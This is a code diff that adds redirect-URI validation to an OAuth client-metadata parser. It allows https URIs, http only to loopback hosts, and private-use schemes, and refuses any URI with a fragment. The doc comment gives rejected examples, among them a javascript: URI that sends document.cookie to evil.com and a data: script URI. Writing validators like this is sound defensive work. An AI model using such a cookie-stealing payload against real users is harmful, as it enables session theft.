@@ -16,15 +16,51 @@ const FETCH_TIMEOUT_MS = msOf("5s");
 /** The longest document we read, in characters: the 5 KB the spec suggests as a bound. */
 const MAX_DOCUMENT_CHARACTERS = 5_000;
 
-/** The hosts a native app's redirect may use on a port of its own each time (RFC 8252 §7.3). */
+/**
+ * The hosts a native app's redirect may use over http, on a port of its own each time (RFC 8252
+ * §7.3): the machine itself, never one across the network.
+ */
 const LOOPBACK_HOSTS = ["localhost", "127.0.0.1", "[::1]"];
 
-/** The fields we read; a document has many more, which are left out rather than refused. */
+/**
+ * A native app's private-use URI scheme, a domain it owns written backwards (RFC 8252 §7.1), as
+ * URL gives a protocol: lower case, with its colon. A scheme with no dot is never one, which leaves
+ * out every scheme a browser runs or reads itself:
+ *   "com.example.app:" → matches;  "javascript:", "data:", "vbscript:", "file:", "blob:" → none
+ */
+const PRIVATE_USE_SCHEME = /^[a-z][a-z0-9+-]*(\.[a-z0-9+-]+)+:$/u;
+
+/**
+ * Whether an app may send the user back to this address: https anywhere, http only to the machine
+ * itself, where a native app listens (RFC 8252 §7.3), or a native app's private-use scheme (§7.1);
+ * never with a fragment (RFC 6749 §3.1.2). The consent page sends the browser there from our
+ * origin, so any other scheme could run script as us, or send the code across the network in the
+ * clear:
+ *   "https://claude.ai/api/mcp/auth_callback", "http://127.0.0.1:3118/callback",
+ *   "com.example.app:/oauth" → true
+ *   "javascript:fetch('//evil.com/'+document.cookie)//", "data:text/html,<script>…",
+ *   "http://evil.com/callback", "https://claude.ai/callback#x", "not a url" → false
+ */
+export function isSafeRedirect(uri: string): boolean {
+	const url = URL.parse(uri);
+	if (url === null || url.hash !== "") return false;
+	if (url.protocol === "https:") return true;
+	if (url.protocol === "http:") return LOOPBACK_HOSTS.includes(url.hostname);
+	return PRIVATE_USE_SCHEME.test(url.protocol);
+}
+
+/** An address an app may send the user back to (isSafeRedirect). */
+export const RedirectUriSchema = z.string().refine(isSafeRedirect);
+
+/**
+ * The fields we read; a document has many more, which are left out rather than refused. A document
+ * listing one unsafe redirect is refused whole: it is no honest app's.
+ */
 const ClientDocumentSchema = z.object({
 	client_id: z.string(),
 	/** A name we can't show, blank or not text, is no name: "  " → undefined. */
 	client_name: z.string().trim().min(1).optional().catch(undefined),
-	redirect_uris: z.array(z.string()),
+	redirect_uris: z.array(RedirectUriSchema).min(1),
 });
 
 /** An app, as the consent page shows it: named as it names itself, or by its host when it does not. */
